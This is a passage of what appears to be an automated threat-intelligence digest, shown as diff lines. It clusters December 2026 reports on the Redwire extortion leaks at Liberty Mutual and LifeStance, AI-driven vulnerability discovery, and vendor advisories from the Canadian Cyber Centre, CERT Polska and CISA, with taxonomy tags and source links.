claim information. They group also claims it stole photos of home interiors, exteriors, and roofs taken during the home-scan process. Liberty Mutual Insurance Company is a US-based diversified global insurer. It offers a wide range of insurance products around the world. Redwire is a relatively new group. It has named four organizations on its leak site, including Liberty Mutual and LifeStance. Screenshot taken at the time of writing “Today we are leaking the following data (47 GB compressed): 165,014 insurance project records with customer names, home addresses, property details, conditions, and claim information 257,063 customer home photos, interiors, exteriors, roofs, and property documentation.” An earlier listing gave Liberty Mutual 48 hours to contact the group. Redwire claims it had already contacted the insurer privately and received no response. Redwire claims companies that pay will receive deletion logs containing SHA-256 hashes and timestamps, a vulnerability report detailing how the hackers gained access, and, if needed, a copy of the stolen data. The emails seen by BleepingComputer direct customers to the leak site without demanding payment. Emailing customers directly appears to be another way to put pressure on the insurer. How to stay safe We suggest checking Liberty Mutual’s website for updates and being skeptical of messages that appear to come from the company. Look for unfamiliar sender addresses or strange links, and be especially wary of urgent requests for money or personal information. A few other things to keep in mind: Treat any email about this breach carefully. Don’t reply, click links, or download files. Go directly to Liberty Mutual’s official website or app for updates. Watch for targeted phishing. If the data was leaked as Redwire claims, scammers could use details about your home or insurance claim to make their messages more convincing. Consider setting up identity and credit monitoring. Identity monitoring can alert you if it finds your personal information online. Credit monitoring can alert you to changes on your credit report, such as a new account you don’t recognize. Let’s face it, an incognito window can only do so much. Breaches, dark web trading, credit fraud. Malwarebytes Identity Theft Protection monitors for all of it, alerts you fast, and comes with identity theft insurance. SHARE THIS ARTICLE About the author Pieter Arntz Malware Intelligence Researcher Was a Microsoft MVP in consumer security for 12 years running. Can speak four languages. Smells of rich mahogany and leather-bound books. LATEST ARTICLES Bugs Chrome update fixes six critical vulnerabilities December 9, 2026 Google’s December 8 Chrome update
+```
+
+#### Corroborating sources (1)
+
+- **Malwarebytes Blog** (threat_research_primary)
+  - Title: Hackers claim they leaked Liberty Mutual customers’ home photos
+  - Published: 2026-12-07T12:36:16+00:00
+  - Link: https://www.malwarebytes.com/blog/data-breaches/2026/12/hackers-claim-they-leaked-liberty-mutual-customers-home-photos
+  - Summary: The Redwire extortion group emailed directly, while Liberty Mutual investigates a vendor that handled insurance claim photos in its app.
+
+### Cluster a874b6302b — score 14
+
+- Title: Extortion gang emails LifeStance patients a link to leaked data
+- Source: Malwarebytes Blog (threat_research_primary)
+- Published: 2026-12-04T15:52:15+00:00
+- Link: https://www.malwarebytes.com/blog/data-breaches/2026/12/extortion-gang-emails-lifestance-patients-a-link-to-leaked-data
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- threat_categories: phishing_social_eng, ransomware_extortion
+- affected_industries: financial_services
+- content_type: incident_report
+- confidence_tier: tier_1_primary_research
+
+#### Primary article taxonomy
+- threat_categories: ransomware_extortion, phishing_social_eng
+- affected_industries: financial_services
+- content_type: incident_report
+- confidence_tier: tier_1_primary_research
+
+#### Summary
+
+```
+The mental health provider confirmed a breach at one of its vendors and is urging patients to avoid links in the emails.
+```
+
+#### Full body
+
+```
+Data breaches , News Extortion gang emails LifeStance patients a link to leaked data by Pieter Arntz | December 4, 2026 In this article Hackers emailed some LifeStance patients directly with links to leaked data The leak included contact details and, in some cases, appointment dates and provider names If you get one of these emails, don’t reply, click links, or download files Some patients of LifeStance Health, a large US mental health provider, found an unwelcome email in their inboxes this week from an extortion group calling itself Redwire. The group said it had stolen about 2.1 million patient records and linked to a site where the data could be downloaded. LifeStance confirmed a breach at a vendor and is still investigating how many patients were affected. LifeStance says a third party gained unauthorized access to some LifeStance data stored on a vendor’s systems. The company says the breach appears to have been confined to a third-party patient engagement vendor, which had no access to LifeStance’s electronic health records system. LifeStance believes the data included patient names, phone numbers, and email addresses, plus “other limited data elements.” So far, it has found no indication that Social Security numbers, insurance policy numbers, financial data, or electronic health records were involved. The investigation is ongoing. LifeStance says patients can continue to receive care as usual. LifeStance Health is a US-based mental health provider. Its online platform helps therapists and other mental health providers manage their practices and collect patients’ personal and billing information. It also offers a portal where patients can check their records. LifeStance’s website says its software is used by more than 8,000 providers across the United States, so the breach potentially affects a lot of people. The Redwire hacking group claims it stole over 2 million records. It also lists 357,000 survey responses, 279,500 patient reviews, 8,700 customer tickets, and 245,000 business location records. TechCrunch saw a copy of the data and verified a portion against public records. It contained names, email addresses, phone numbers, and referral sources. Some records included the name of the patient’s mental health provider. LifeStance says it has found no indication that insurance policy numbers were involved. However, Redwire claims it obtained patients’ insurance carrier names and appointment dates. How to stay safe LifeStance runs more than 575 in-person clinics in 35 states, plus online services. Even without clinical records, a list tying someone’s name, phone number, and email address to a mental health provider is valuable to scammers. Reviews and support tickets can add context that makes a phishing message more convincing. TechCrunch reported that the emails appeared to come from compromised email accounts. In the message, Redwire claimed it had asked LifeStance for payment to keep the files private and that the company hadn’t paid. Awareness is important, because forewarned is forearmed. You may receive an email from Redwire. The emails reported so far appear to have come from hacked email accounts. LifeStance says some patients have received messages with links to download the data. It advises against clicking links or downloading anything from these messages. It also says it won’t ask for sensitive information in unsolicited calls, texts, or emails. Don’t reply to these messages. For updates, go directly to the official online notice . Watch for follow-up phishing emails that use details from the breach to make them more believable. If you’re unsure whether a message is a scam, the free Malwarebytes Scam Guard can help you assess it and decide what to do next. Let’s face it, an incognito window can only do so much. Breaches, dark web trading, credit fraud. Malwarebytes Identity Theft Protection monitors for all of it, alerts you fast, and comes with identity theft insurance. SHARE THIS ARTICLE About the author
+```
+
+#### Corroborating sources (1)
+
+- **Malwarebytes Blog** (threat_research_primary)
+  - Title: Extortion gang emails LifeStance patients a link to leaked data
+  - Published: 2026-12-04T15:52:15+00:00
+  - Link: https://www.malwarebytes.com/blog/data-breaches/2026/12/extortion-gang-emails-lifestance-patients-a-link-to-leaked-data
+  - Summary: The mental health provider confirmed a breach at one of its vendors and is urging patients to avoid links in the emails.
+
+### Cluster 049a673780 — score 14
+
+- Title: What AI-scale vulnerability discovery means for preemptive cyber defense
+- Source: Silent Push (threat_research_primary)
+- Published: 2026-12-03T20:26:58+00:00
+- Link: https://www.silentpush.com/blog/ai-vulnerability-discovery-preemptive-cyber-defense/
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- affected_products: Anthropic/Claude
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_primary_research
+
+#### Primary article taxonomy
+- affected_products: Anthropic/Claude
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_primary_research
+
+#### Summary
+
+```
+AI vulnerability discovery pushed CVE disclosures past 100,000 in 2026. Here is what Gartner, the FBI and CISA are saying, and how preemptive cyber defense finds attack infrastructure while it is still being built. The post What AI-scale vulnerability discovery means for preemptive cyber defense appeared first on Silent Push .
+```
+
+#### Full body
+
+```
+What AI-scale vulnerability discovery means for preemptive cyber defense Preemptive Cyber Defense Blog December 3, 2026 Charlotte Mackie Pawson Key takeaways CVE volume more than doubled in 2026: disclosures passed 100,000, and under 1% of them carry confirmed exploitation. Gartner has moved its position: volume-driven patching is obsolete, patch speed is a vanity metric, and security leaders should work to a maximum tolerable exposure time instead. The AI-driven intrusions used no CVEs: the activity the FBI and CISA warned about in November ran on exposed services, leaked credentials and cloud misconfigurations. Attack infrastructure is set up before a campaign: domains, hosting and command and control are put in place first, and they are visible on the public internet. Silent Push tracks AOF infrastructure during setup: dedicated AOF feeds cover ARTEX and other agentic offensive frameworks, including consoles that operators have renamed. How much did AI vulnerability discovery increase CVE volume in 2026? Frontier AI models have made vulnerability discovery cheap enough to run at scale. CVE disclosures passed 100,000 in 2026, more than double the 2025 total, yet the share with confirmed exploitation stayed under 1% . CISA added 302 vulnerabilities to its Known Exploited Vulnerabilities catalog over the same period, compared with 245 across the whole of 2025. Source: Black Kite, Vulnerabilities Hit 100,000 (November 2026) Anthropic reported in May 2026 that Claude Mythos Preview had identified more than 23,000 potential vulnerabilities across more than 1,000 open source projects, and external security firms who reviewed a sample of those findings confirmed most of what they looked at. For most teams, that adds a lot of triage work for little gain, since so few of the new findings are ever exploited. The practical questions are whether a given vulnerability affects you, and whether anyone is preparing to use it against you. Defenders are already adjusting how they prioritize. The SANS 2026 Exposure Management Survey found that 44% of organizations now put asset criticality and known exploit availability at the top of their prioritization factors, effectively level with CVSS severity at 43%. The same survey found most organizations pull findings from six or more systems, and few have centralized that data. Why don’t CVSS and EPSS scores show whether an attacker is targeting you? CVSS describes a flaw in isolation, and EPSS estimates the probability that someone exploits it. Exploit feeds and the KEV catalog add whether a vulnerability has been used somewhere. None of these show whether an actor with an interest in your sector is setting up infrastructure to use it. Most of the year’s CVEs were never scored under CVSS at all , and thousands of the ones that were scored are rated high or critical. The time available to work through them has also shortened. The 2026 Microsoft Digital Defense Report puts the disclosure-to-exploitation window at single-digit days for the vulnerabilities attackers use. Exposure management tells you which assets you own and which are reachable. Signs that an actor is preparing to target you show up elsewhere, in the domains, hosting and certificates they set up before a campaign. Tracking that infrastructure is what preemptive cyber defense does. What does Gartner recommend for CVE overload in 2026? Gartner has published several notes on this. An August 2026 note on frontier AI and vulnerability management says that frontier AI models have rendered traditional volume-driven patching obsolete, that how fast we patch is now a vanity metric, and that strategies should focus on maximum tolerable exposure time through threat-aware prioritization. An October 2026 note on exposure management for the AI era tells security leaders to move beyond dogmatic patch counts and static SLAs. In a First Take published in October , Gartner advised organizations to establish a preemptive exposure management mindset, reas
+```
+
+#### Corroborating sources (1)
+
+- **Silent Push** (threat_research_primary)
+  - Title: What AI-scale vulnerability discovery means for preemptive cyber defense
+  - Published: 2026-12-03T20:26:58+00:00
+  - Link: https://www.silentpush.com/blog/ai-vulnerability-discovery-preemptive-cyber-defense/
+  - Summary: AI vulnerability discovery pushed CVE disclosures past 100,000 in 2026. Here is what Gartner, the FBI and CISA are saying, and how preemptive cyber defense finds attack infrastructure while it is still being built. The post What AI-scale vulnerability discovery means for preemptive cyber defense appeared first on Silent Push .
+
+### Cluster a3500ca19c — score 14
+
+- Title: Microsoft security advisory – December 2026 monthly rollup (AV26-1243)
+- Source: Canadian Centre for Cyber Security (government_authoritative)
+- Published: 2026-12-08T19:58:54+00:00
+- Link: https://cyber.gc.ca/en/alerts-advisories/microsoft-security-advisory-december-2026-monthly-rollup-av26-1243
+- Fetch status: ok
+- Member count: 3
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- affected_products: Azure
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- affected_products: Azure
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Full body
+
+```
+Microsoft security advisory – December 2026 monthly rollup (AV26-1243) Serial number: AV26-1243 Date: December 8, 2026 As of December 8, 2026, Microsoft is affected by vulnerabilities in the following products: .NET 10.0 .NET 11.0 Azure API Management (APIM) Azure Center for SAP Solutions Azure CycleCloud Azure DevOps Azure Functions Azure Portal Azure SQL Database Azure Storage Blobs client library for .NET Microsoft 365 Apps for Enterprise Microsoft Authentication Library (MSAL) Microsoft Authenticator for Android Microsoft Copilot Microsoft Defender for Endpoint EDR sensor Microsoft Defender for Identity Microsoft Dynamics 365 Microsoft Entra Connect Microsoft Exchange Online Microsoft Exchange Server Subscription Edition RTM Microsoft Identity Manager Microsoft Office 2016 Microsoft Office 2019 Microsoft Office 365 Microsoft Office LTSC Microsoft Office LTSC 2021 Microsoft Office LTSC 2024 Microsoft Office for Android Microsoft SQL Server 2017 Microsoft SQL Server 2019 Microsoft SQL Server 2022 Microsoft SQL Server 2025 Microsoft SQL Server Integration Services Microsoft SharePoint Online Microsoft SharePoint Server Subscription Edition Microsoft Teams SDK Microsoft Tunnel VPN Gateway Microsoft Visual Studio 2017 Microsoft Visual Studio 2019 Microsoft Visual Studio 2022 Microsoft Visual Studio 2026 Office Online Server RD Core Linux SDK Visual Studio Code Windows 10 Version 1607 Windows 10 Version 1809 Windows 10 Version 21H2 Windows 10 Version 22H2 Windows 11 Version 23H2 Windows 11 Version 24H2 Windows 11 Version 25H2 Windows 11 Version 26H1 Windows 11 Version 26H2 Windows 11 version 26H1 Windows App Client for Windows Desktop Windows App for Mac Windows Server 2012 Windows Server 2012 R2 Windows Server 2016 Windows Server 2019 Windows Server 2022 Windows Server 2025 Windows Subsystem for Linux (WSL2) The Cyber Centre encourages users and administrators to review the provided web link and apply any necessary updates as they become available. December 2026 Security Updates Date modified: 2026-12-08
+```
+
+#### Corroborating sources (1)
+
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: Microsoft security advisory – December 2026 monthly rollup (AV26-1243)
+  - Published: 2026-12-08T19:58:54+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/microsoft-security-advisory-december-2026-monthly-rollup-av26-1243
+
+### Cluster 9931693046 — score 14
+
+- Title: Qualcomm security advisory (AV26-1241)
+- Source: Canadian Centre for Cyber Security (government_authoritative)
+- Published: 2026-12-08T18:52:22+00:00
+- Link: https://cyber.gc.ca/en/alerts-advisories/qualcomm-security-advisory-av26-1241
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_1_government
+
+#### Full body
+
+```
+Qualcomm security advisory (AV26-1241) Serial number: AV26-1241 Date: December 8, 2026 As of December 8, 2026, Qualcomm published a security bulletin to address vulnerabilities affecting Qualcomm products. The Cyber Centre encourages users and administrators to review the provided web link and apply any necessary updates as they become available. December 2026 Security Bulletin Date modified: 2026-12-08
+```
+
+#### Corroborating sources (1)
+
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: Qualcomm security advisory (AV26-1241)
+  - Published: 2026-12-08T18:52:22+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/qualcomm-security-advisory-av26-1241
+
+### Cluster abb4896c71 — score 14
+
+- Title: Vulnerabilities in SDMC NME5410_MESH router software
+- Source: CERT Poland (government_authoritative)
+- Published: 2026-12-08T12:55:00+00:00
+- Link: https://cert.pl/en/posts/2026/12/CVE-2026-141248/
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: CVE-2026-141248, CVE-2026-141251
+
+#### Cluster taxonomy (union across members)
+- threat_categories: vulnerability_disclosure
+- cve_ids: CVE-2026-141248, CVE-2026-141249, CVE-2026-141250, CVE-2026-141251
+- urgency_signals: preauth_unauth
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- threat_categories: vulnerability_disclosure
+- cve_ids: CVE-2026-141248, CVE-2026-141251, CVE-2026-141249, CVE-2026-141250
+- urgency_signals: preauth_unauth
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Summary
+
+```
+CERT Polska has received a report about 4 vulnerabilities (from CVE-2026-141248 to CVE-2026-141251) found in SDMC NME5410_MESH router software.
+```
+
+#### Full body
+
+```
+Vulnerabilities in SDMC NME5410_MESH router software 08 December 2026 | CERT Polska | #vulnerability , #warning , #cve CVE ID CVE-2026-141248 Publication date 08 December 2026 Vendor SDMC Product NME5410_MESH Vulnerable versions All before S09.44.03.105 Vulnerability type (CWE) Weak Authentication ( CWE-1390 ) Report source Report to CERT Polska CVE ID CVE-2026-141249 Publication date 08 December 2026 Vendor SDMC Product NME5410_MESH Vulnerable versions All before S09.44.03.105 Vulnerability type (CWE) Improper neutralization of input during web page generation ('cross-site scripting') ( CWE-79 ) Report source Report to CERT Polska CVE ID CVE-2026-141250 Publication date 08 December 2026 Vendor SDMC Product NME5410_MESH Vulnerable versions All before S09.44.03.105 Vulnerability type (CWE) Improper neutralization of special elements used in an OS command ('OS command injection') ( CWE-78 ) Report source Report to CERT Polska CVE ID CVE-2026-141251 Publication date 08 December 2026 Vendor SDMC Product NME5410_MESH Vulnerable versions All before S09.44.03.105 Vulnerability type (CWE) Improper neutralization of input during web page generation ('cross-site scripting') ( CWE-79 ) Report source Report to CERT Polska Description CERT Polska has received a report about vulnerabilities in SDMC NME5410_MESH router software and participated in coordination of their disclosure. The vulnerability CVE-2026-141248 : SDMC NME5410_MESH router is vulnerable to an authentication bypass in the management access control. The device accepts a null session identifier as a valid unauthenticated session with extensive permissions. An attacker on the local network can access both the management API and the web UI without providing any credentials, gaining unauthenticated access to privileged management functionality on the device. The vulnerability CVE-2026-141249 : SDMC NME5410_MESH router is vulnerable to Stored Cross-Site Scripting in the parental controls feature. An attacker with admin privileges on the local network can submit an arbitrary JSON-RPC POST request to persist JavaScript inside a parental control rule. When an administrator opens the parental control list, the injected script executes in the victim's browser, which may lead to session abuse or actions being performed as the administrator. The vulnerability CVE-2026-141250 : SDMC NME5410_MESH router is vulnerable to unauthenticated OS command injection in the diagnostic ping functionality. The user-controlled address value is passed to the system shell without proper sanitization. An attacker with admin privileges on the same local network can send a JSON-RPC request with a crafted address value containing shell metacharacters to inject arbitrary OS commands, which are executed as root. This allows the attacker to read sensitive files and fully compromise the device. The vulnerability CVE-2026-141251 : SDMC NME5410_MESH router is vulnerable to Stored Cross-Site Scripting in in the MAC access control functionality. An attacker with admin privileges on the local network can submit a MAC access control rule with a crafted deviceName value to inject persistent JavaScript into the admin interface. When an administrator opens the MAC control list in the web UI, the injected script executes in the victim's browser, which may lead to session abuse or actions being performed as the administrator. Critically, because the device accepts a null ubus session identifier as a valid session (CVE-2026-141248), no authentication is required to exploit these vulnerabilities. These issues were fixed in version S09.44.03.105. Credits We thank u0k1k for the responsible vulnerability report. More about the coordinated vulnerability disclosure process at CERT Polska can be found at https://cert.pl/en/cvd/ .
+```
+
+#### Corroborating sources (1)
+
+- **CERT Poland** (government_authoritative)
+  - Title: Vulnerabilities in SDMC NME5410_MESH router software
+  - Published: 2026-12-08T12:55:00+00:00
+  - Link: https://cert.pl/en/posts/2026/12/CVE-2026-141248/
+  - Summary: CERT Polska has received a report about 4 vulnerabilities (from CVE-2026-141248 to CVE-2026-141251) found in SDMC NME5410_MESH router software.
+
+### Cluster 26e991fa37 — score 14
+
+- Title: Vulnerabilities in Quick.CMS software
+- Source: CERT Poland (government_authoritative)
+- Published: 2026-12-08T10:55:00+00:00
+- Link: https://cert.pl/en/posts/2026/12/CVE-2026-40554/
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: CVE-2026-40554, CVE-2026-40555
+
+#### Cluster taxonomy (union across members)
+- threat_categories: vulnerability_disclosure
+- cve_ids: CVE-2026-40554, CVE-2026-40555
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- threat_categories: vulnerability_disclosure
+- cve_ids: CVE-2026-40554, CVE-2026-40555
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Summary
+
+```
+CERT Polska has received a report about 2 vulnerabilities (CVE-2026-40554 and CVE-2026-40555) found in Quick.CMS software.
+```
+
+#### Full body
+
+```
+Vulnerabilities in Quick.CMS software 08 December 2026 | CERT Polska | #vulnerability , #warning , #cve CVE ID CVE-2026-40554 Publication date 08 December 2026 Vendor OpenSolution Product Quick.CMS Vulnerable versions All through 6.8 Vulnerability type (CWE) Improperly Controlled Modification of Dynamically-Determined Object Attributes ( CWE-915 ) Report source Report to CERT Polska CVE ID CVE-2026-40555 Publication date 08 December 2026 Vendor OpenSolution Product Quick.CMS Vulnerable versions All through 6.8 Vulnerability type (CWE) External Control of System or Configuration Setting ( CWE-15 ) Report source Report to CERT Polska Description CERT Polska has received a report about vulnerabilities in Quick.CMS software and participated in coordination of their disclosure. The vulnerability CVE-2026-40554 : Quick.CMS is vulnerable to Unrestricted Mass Assignment in the Settings module. The application processes the entire $_POST superglobal when saving settings and passes all userâsupplied key-value pairs to the configuration writer with only minimal blacklist of disallowed fields. As a result, an authenticated administrator can submit arbitrary parameter names that overwrite securityâsensitive configuration options stored in executable PHP configuration files. The vulnerability CVE-2026-40555 : Quick.CMS improperly restricts updates to executable PHP configuration files. The configuration writer blindly applies attackerâcontrolled key names to overwrite matching config entries in PHP files, without validating whether those configuration options are safe or intended to be modified. Although values are sanitized for syntax, the semantic meaning of the configuration can be altered to weaken security boundaries. When chained with CVE-2026-40554 this vulnerability allows to manipulate config variables to accept upload of dangerous filetypes (e.g. .php) which may lead to execution of arbitrary PHP code uploaded by an authenticated administrator. These issues affect all software versions. VENDOR NOTE: The vendor does not plan to implement a fix due to the very low risk of exploitation and the negative impact on system flexibility and extension compatibility. Additional protection can be achieved by disabling configuration saving through the administration panel. Credits We thank Arkadiusz Marta for the responsible vulnerability report. More about the coordinated vulnerability disclosure process at CERT Polska can be found at https://cert.pl/en/cvd/ .
+```
+
+#### Corroborating sources (1)
+
+- **CERT Poland** (government_authoritative)
+  - Title: Vulnerabilities in Quick.CMS software
+  - Published: 2026-12-08T10:55:00+00:00
+  - Link: https://cert.pl/en/posts/2026/12/CVE-2026-40554/
+  - Summary: CERT Polska has received a report about 2 vulnerabilities (CVE-2026-40554 and CVE-2026-40555) found in Quick.CMS software.
+
+### Cluster eb3eadc8bc — score 14
+
+- Title: Siemens Mendix OIDC Provider
+- Source: CISA Advisories (government_authoritative)
+- Published: 2026-12-08T12:00:00+00:00
+- Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-08
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: CVE-2026-124981
+
+#### Cluster taxonomy (union across members)
+- affected_industries: critical_infrastructure, manufacturing_industrial
+- cve_ids: CVE-2026-124981
+- urgency_signals: preauth_unauth
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- affected_industries: critical_infrastructure, manufacturing_industrial
+- cve_ids: CVE-2026-124981
+- urgency_signals: preauth_unauth
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Summary
+
+```
+View CSAF Summary Mendix OIDC Provider contains a token verification vulnerability that could allow an remote attack to hijack an Account. Siemens has released new versions for the affected products and recommends to update to the latest versions. The following versions of Siemens Mendix OIDC Provider are affected: Mendix OIDC Provider (Mendix 10 compatible) vers:intdot/<6.0.0 (CVE-2026-124981) Mendix OIDC Provider (Mendix 11 compatible) vers:intdot/<6.0.0 (CVE-2026-124981) Mendix OIDC Provider (Mendix 9 compatible) vers:intdot/<4.3.0 (CVE-2026-124981) CVSS Vendor Equipment v3 8.7 Siemens Mendix OIDC Provider (Mendix 10 compatible) 1 Vulnerability Improper Verification of Cryptographic Signature Background Critical Infrastructure Sectors: Critical Manufacturing, Energy Countries/Areas Deployed: Worldwide Company Headquarters Location: Germany Vulnerabilities CVE-2026-124981 Affected versions of the module do not properly validate the integrity of JWTs submitted to the OIDC Provider Tok
+```
+
+#### Full body
+
+```
+ICS Advisory Siemens Mendix OIDC Provider Release Date December 08, 2026 Alert Code ICSA-26-342-08 Related topics: Industrial Control System Vulnerabilities , Industrial Control Systems View CSAF Summary Mendix OIDC Provider contains a token verification vulnerability that could allow an remote attack to hijack an Account. Siemens has released new versions for the affected products and recommends to update to the latest versions. The following versions of Siemens Mendix OIDC Provider are affected: Mendix OIDC Provider (Mendix 10 compatible) vers:intdot/<6.0.0 (CVE-2026-124981) Mendix OIDC Provider (Mendix 11 compatible) vers:intdot/<6.0.0 (CVE-2026-124981) Mendix OIDC Provider (Mendix 9 compatible) vers:intdot/<4.3.0 (CVE-2026-124981) CVSS Vendor Equipment v3 8.7 Siemens Mendix OIDC Provider (Mendix 10 compatible) 1 Vulnerability Improper Verification of Cryptographic Signature Background Critical Infrastructure Sectors: Critical Manufacturing, Energy Countries/Areas Deployed: Worldwide Company Headquarters Location: Germany Vulnerabilities CVE-2026-124981 Affected versions of the module do not properly validate the integrity of JWTs submitted to the OIDC Provider Token Introspection endpoint, allowing tokens to be associated with legitimate token records based solely on their jti value. This could allow unauthenticated remote attackers to hijack an account (session) when gaining access to an jti of an active token. Read More 3 Affected Products Mendix OIDC Provider (Mendix 10 compatible) < V6.0.0 Product Status: known_affected Remediations Mitigation Ensure that Resource Servers independently validate the cryptographic signature of incoming JWTs before accepting them, rather than relying solely on the OIDC Provider's Token Introspection endpoint to verify token validity. Vendor fix Update to V6.0.0 or later version Mendix OIDC Provider (Mendix 11 compatible) < V6.0.0 Product Status: known_affected Remediations Mitigation Ensure that Resource Servers independently validate the cryptographic signature of incoming JWTs before accepting them, rather than relying solely on the OIDC Provider's Token Introspection endpoint to verify token validity. Vendor fix Update to V6.0.0 or later version Mendix OIDC Provider (Mendix 9 compatible) < V4.3.0 Product Status: known_affected Remediations Mitigation Ensure that Resource Servers independently validate the cryptographic signature of incoming JWTs before accepting them, rather than relying solely on the OIDC Provider's Token Introspection endpoint to verify token validity. Vendor fix Update to V4.3.0 or later version Additional Metrics Relevant CWE: CWE-347 Improper Verification of Cryptographic Signature CVSS Version Base Score Base Severity Vector String 3.1 8.7 HIGH CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:C/C:H/I:H/A:N View CVE Details Acknowledgments Siemens ProductCERT reported this vulnerability to CISA. General Recommendations As a general security measure, Siemens strongly recommends to protect network access to devices with appropriate mechanisms. In order to operate the devices in a protected IT environment, Siemens recommends to configure the environment according to Siemens' operational guidelines for Industrial Security (Download: https://www.siemens.com/cert/operational-guidelines-industrial-security), and to follow the recommendations in the product manuals. Additional information on Industrial Security by Siemens can be found at: https://www.siemens.com/industrialsecurity Additional Resources For further inquiries on security vulnerabilities in Siemens products and solutions, please contact the Siemens ProductCERT: https://www.siemens.com/cert/advisories Terms of Use The use of Siemens Security Advisories is subject to the terms and conditions listed on: https://www.siemens.com/productcert/terms-of-use. Recommended Practices CISA recommends users take defensive measures to minimize the risk of exploitation of these vulnerabilities. Minimize network exposure for all control system
+```
+
+#### Corroborating sources (1)
+
+- **CISA Advisories** (government_authoritative)
+  - Title: Siemens Mendix OIDC Provider
+  - Published: 2026-12-08T12:00:00+00:00
+  - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-08
+  - Summary: View CSAF Summary Mendix OIDC Provider contains a token verification vulnerability that could allow an remote attack to hijack an Account. Siemens has released new versions for the affected products and recommends to update to the latest versions. The following versions of Siemens Mendix OIDC Provider are affected: Mendix OIDC Provider (Mendix 10 compatible) vers:intdot/<6.0.0 (CVE-2026-124981) Mendix OIDC Provider (Mendix 11 compatible) vers:intdot/<6.0.0 (CVE-2026-124981) Mendix OIDC Provider (Mendix 9 compatible) vers:intdot/<4.3.0 (CVE-2026-124981) CVSS Vendor Equipment v3 8.7 Siemens Mendix OIDC Provider (Mendix 10 compatible) 1 Vulnerability Improper Verification of Cryptographic Signature Background Critical Infrastructure Sectors: Critical Manufacturing, Energy Countries/Areas Deployed: Worldwide Company Headquarters Location: Germany Vulnerabilities CVE-2026-124981 Affected versions of the module do not properly validate the integrity of JWTs submitted to the OIDC Provider Tok
+
+### Cluster 69385e250b — score 14
+
+- Title: CISA Malcolm
+- Source: CISA Advisories (government_authoritative)
+- Published: 2026-12-08T12:00:00+00:00
+- Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-02
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: CVE-2026-117672, CVE-2026-129519, CVE-2026-130431, CVE-2026-131908, CVE-2026-133559
+
+#### Cluster taxonomy (union across members)
+- affected_industries: critical_infrastructure, manufacturing_industrial
+- cve_ids: CVE-2026-117672, CVE-2026-129519, CVE-2026-130431, CVE-2026-131908, CVE-2026-133559
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- affected_industries: critical_infrastructure, manufacturing_industrial
+- cve_ids: CVE-2026-117672, CVE-2026-129519, CVE-2026-130431, CVE-2026-131908, CVE-2026-133559
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Summary
+
+```
+View CSAF Summary Successful exploitation of this vulnerability could allow an attacker to read and write data, bypass login requirements, inject fabricated indicators, leak exception detail, or execute scripts. The following versions of CISA Malcolm are affected: Malcolm <=v26.10.0 (CVE-2026-117672, CVE-2026-129519, CVE-2026-130431, CVE-2026-131908, CVE-2026-133559, CVE-2026-133567, CVE-2026-134586, CVE-2026-134901, CVE-2026-140180, CVE-2026-140264) CVSS Vendor Equipment v3 9.3 CISA Malcolm 7 Vulnerabilities Generation of Error Message Containing Sensitive Information, Unintended Proxy or Intermediary ('Confused Deputy'), Improper Certificate Validation, Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting'), Missing Authentication for Critical Function, Improper Limitation of a Pathname to a Restricted Directory ('Path Traversal'), Incorrect Authorization Background Critical Infrastructure Sectors: Energy, Information Technology, Water and Wastewater Sys
+```
+
+#### Full body
+
+```
+ICS Advisory CISA Malcolm Release Date December 08, 2026 Alert Code ICSA-26-342-02 Related topics: Industrial Control System Vulnerabilities , Industrial Control Systems View CSAF Summary Successful exploitation of this vulnerability could allow an attacker to read and write data, bypass login requirements, inject fabricated indicators, leak exception detail, or execute scripts. The following versions of CISA Malcolm are affected: Malcolm <=v26.10.0 (CVE-2026-117672, CVE-2026-129519, CVE-2026-130431, CVE-2026-131908, CVE-2026-133559, CVE-2026-133567, CVE-2026-134586, CVE-2026-134901, CVE-2026-140180, CVE-2026-140264) CVSS Vendor Equipment v3 9.3 CISA Malcolm 7 Vulnerabilities Generation of Error Message Containing Sensitive Information, Unintended Proxy or Intermediary ('Confused Deputy'), Improper Certificate Validation, Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting'), Missing Authentication for Critical Function, Improper Limitation of a Pathname to a Restricted Directory ('Path Traversal'), Incorrect Authorization Background Critical Infrastructure Sectors: Energy, Information Technology, Water and Wastewater Systems Countries/Areas Deployed: Worldwide Company Headquarters Location: United States Vulnerabilities Expand All + CVE-2026-117672 Malcolm contains an information exposure 